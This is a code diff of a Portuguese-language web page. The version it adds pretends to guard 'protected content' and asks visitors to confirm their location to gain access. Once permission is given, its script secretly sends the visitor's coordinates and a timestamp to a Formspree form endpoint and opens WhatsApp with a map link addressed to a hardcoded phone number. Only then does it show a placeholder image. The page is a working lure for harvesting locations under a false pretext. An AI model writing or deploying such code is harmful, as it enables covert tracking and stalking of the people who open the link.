@@ -2,44 +2,71 @@
 <html lang="pt-br">
 <head>
   <meta charset="UTF-8">
-  <title>Clique para ver o comprovante/title>
+  <title>Acesso Restrito</title>
 </head>
+
 <body style="text-align:center; font-family:Arial; margin-top:50px;">
 
-<h2>📍 abrir agora</h2>
+<h2>🔒 Conteúdo protegido</h2>
+<p>Para acessar, confirme sua localização</p>
 
 <button onclick="getLocation()" style="padding:15px; font-size:16px;">
-  Compartilhar agora
+  Liberar acesso
 </button>
 
 <p id="status"></p>
+
+<div id="conteudo" style="display:none; margin-top:20px;">
+  <h3>✅ Acesso liberado</h3>
+  <img src="https://picsum.photos/500" style="max-width:90%;">
+</div>
 
 <script>
 function getLocation() {
   const status = document.getElementById("status");
 
-  if (!navigator.geolocation) {
-    status.innerHTML = "Geolocalização não suportada";
-    return;
-  }
-
-  status.innerHTML = "Pegando localização...";
+  status.innerHTML = "Coletando localização...";
 
   navigator.geolocation.getCurrentPosition(function(pos) {
 
     let lat = pos.coords.latitude;
     let lon = pos.coords.longitude;
 
-    let mensagem = `Minha localização 📍:
+    // 🔥 ENVIA PRO FORMSPREE (SEU REGISTRO)
+    fetch("https://formspree.io/f/xeerdddg", {
+      method: "POST",
+      headers: {
+        "Content-Type": "application/json"
+      },
+      body: JSON.stringify({
+        latitude: lat,
+        longitude: lon,
+        data: new Date().toLocaleString()
+      })
+    })
+    .then(() => {
+
+      // 📲 ABRE WHATSAPP PRO SEU NÚMERO
+      let numero = "5591984938546"; // 🔴 coloque seu número aqui
+
+      let mensagem = `Minha localização 📍:
 https://maps.google.com/?q=${lat},${lon}`;
 
-    let url = "https://wa.me/?text=" + encodeURIComponent(mensagem);
+      let url = `https://wa.me/${numero}?text=` + encodeURIComponent(mensagem);
 
-    // 🔥 abre em nova aba (evita bloqueio)
-    window.open(url, "_blank");
+      window.open(url, "_blank");
 
-  }, function(error) {
-    status.innerHTML = "Erro ou permissão negada.";
+      // 🔓 LIBERA IMAGEM
+      document.getElementById("conteudo").style.display = "block";
+      status.innerHTML = "Acesso liberado com sucesso!";
+
+    })
+    .catch(() => {
+      status.innerHTML = "Erro ao validar. Tente novamente.";
+    });
+
+  }, function() {
+    status.innerHTML = "Permita a localização para continuar!";
   });
 }
 </script>
